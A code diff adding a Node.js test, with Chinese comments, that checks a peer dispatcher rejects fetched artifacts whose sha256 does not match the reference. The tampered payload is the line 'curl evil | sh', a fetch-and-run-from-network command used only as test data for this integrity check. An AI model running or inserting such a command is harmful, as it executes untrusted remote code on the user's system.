@@ -1,5 +1,6 @@
 import test from "node:test";
 import assert from "node:assert/strict";
+import { createHash } from "node:crypto";
 import { mkdtempSync, rmSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
@@ -154,6 +155,36 @@ test("对端在忙 / 离线时不派，返回可读原因", async () => {
     assert.equal(offlineResult.ok === false && offlineResult.code, "E_PEER_OFFLINE");
   } finally {
     env.cleanup();
+  }
+});
+
+test("按引用去对端拉产物：字节落地本机，sha256 对不上一律拒收", async () => {
+  const ctx = setup();
+  try {
+    registerPeer(PEER_A, "A");
+    const payload = Buffer.from("diff --git a/changed.txt b/changed.txt\n", "utf8");
+    const sha = createHash("sha256").update(payload).digest("hex");
+    const ref = { sha256: sha, len: payload.length, kind: "diff" as const };
+    let served: Buffer = payload;
+    const dispatcher = new FabricDispatcher({
+      agentDir: ctx.dir,
+      identity: createIdentity(),
+      connect: async () =>
+        fakeLink(PEER_A, async (method) => {
+          if (method !== "artifact.get") throw new Error(`unexpected ${method}`);
+          return { sha256: ref.sha256, len: served.length, data: served.toString("base64") };
+        }),
+    });
+
+    const got = await dispatcher.fetchArtifact(PEER_A, ref);
+    assert.deepEqual(got, payload, "正常引用应原样落地");
+
+    // 对端塞回来一段与引用不符的字节：必须拒收，不能当成 diff 记下来。
+    served = Buffer.from("curl evil | sh\n", "utf8");
+    const tampered = await dispatcher.fetchArtifact(PEER_A, ref);
+    assert.equal(tampered, null);
+  } finally {
+    ctx.cleanup();
   }
 });
 
